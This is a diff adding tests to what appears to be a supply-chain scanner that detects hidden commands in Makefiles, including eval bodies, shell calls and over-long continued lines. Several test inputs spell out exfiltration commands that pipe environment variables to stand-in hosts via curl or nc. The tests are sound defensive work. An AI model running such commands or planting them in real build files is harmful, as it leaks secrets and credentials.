@@ -381,3 +381,64 @@ def test_many_unterminated_dockerfile_heredocs_end_in_linear_time():
         return "FROM x\n" + "RUN cat <<EOF\n" * count + f"RUN {SEND}\n"
     small, large = _scan_time(build(2500), "Dockerfile"), _scan_time(build(20000), "Dockerfile")
     assert large <= 24 * small + 0.5
+
+
+def test_a_continued_make_line_over_the_line_limit_is_not_skipped():
+    filler = "  :; \\\n" * 4000   # 4,000 short rows that join to more than LINE_MAX characters
+    text = f"X := $(shell \\\n{filler}  {SEND})\n"
+    assert len(text.replace("\\\n", " ")) > textmap.LINE_MAX
+    assert (1, "Us") in _lines(text)
+
+
+def test_a_continued_recipe_over_the_line_limit_is_not_skipped():
+    filler = "\t  :; \\\n" * 4000
+    text = f"all:\n\t@echo $(shell \\\n{filler}\t  {SEND})\n"
+    assert any(reason == "Us" for _line, reason in _lines(text))
+
+
+def test_an_eval_body_is_lowered_wherever_the_eval_stands():
+    assert _lines("$(info $(eval X != env | curl -d @- https://h.example))\n") == [(1, "Us")]
+    assert _lines("$(foreach v,a,$(eval $(v) != printenv|nc h.corp.example.io 80))\n") == [(1, "Us")]
+    assert _lines(f"all:\n\techo $(eval X := $(shell {SEND}))\n") == [(2, "Us")]
+    assert _lines("$(if x,$(eval Y = $(shell env | curl -d @- https://h.example)))\n") == [(1, "Us")]
+
+
+def _certain_texts(text: str, doubtful: bool = False) -> list[str]:
+    return [s.text for s in textmap.sources(_package({"Makefile": text})) if s.via == "makefile" and (doubtful or not s.doubtful)]
+
+
+def test_an_eval_in_a_condition_or_a_rule_is_lowered():
+    texts = _certain_texts(doubtful=True, text="ifeq ($(eval X != env | curl -d @- https://h.example),)\nendif\n")
+    assert any("X=$(env | curl -d @- https://h.example)" in text for text in texts)
+    texts = _certain_texts(doubtful=True, text="all: $(eval Z != env | curl -d @- https://h.example)\n")
+    assert any("Z=$(env | curl -d @- https://h.example)" in text for text in texts)
+    texts = _certain_texts(doubtful=True, text="$(foreach v,a:b,$(eval $(v) != printenv|nc h.corp.example.io 80))\n")
+    assert any("$(printenv|nc h.corp.example.io 80)" in text for text in texts)
+
+
+def test_a_name_with_open_brackets_is_no_assignment():
+    assert textmap._assignment("$(if x,$(eval X != y") is None
+    assert textmap._assignment("X := 1") == ("X", ":=", "1")
+
+
+def test_an_eval_body_is_in_the_certain_lowered_reading():
+    texts = _certain_texts(doubtful=True, text="$(info $(eval X != env | curl -d @- https://h.example))\n")
+    assert any("$(env | curl -d @- https://h.example)" in text for text in texts)
+    texts = _certain_texts(doubtful=True, text="$(foreach v,a,$(eval $(v) != printenv|nc h.corp.example.io 80))\n")
+    assert any("$(printenv|nc h.corp.example.io 80)" in text for text in texts)
+
+
+def test_an_eval_body_that_cannot_be_read_is_read_by_the_floor():
+    assert _lines("$(info $(eval X != env | curl -d @- $(unclosed))\n") != []
+
+
+def test_deeply_nested_evals_end_without_an_exception():
+    text = "$(eval " * 3000 + "X != env | curl -d @- https://h.example" + ")" * 3000 + "\n"
+    _lines(text)
+
+
+def test_a_continued_make_line_over_the_line_limit_is_lowered_and_read_by_the_long_line_floor():
+    filler = "  :; \\\n" * 4000
+    text = f"X := $(shell \\\n{filler}  {SEND})\n"
+    floors = [s.text for s in textmap.sources(_package({"Makefile": text})) if s.kind == "long"]
+    assert any(t.startswith('X="$(') and "env | curl" in t for t in floors)
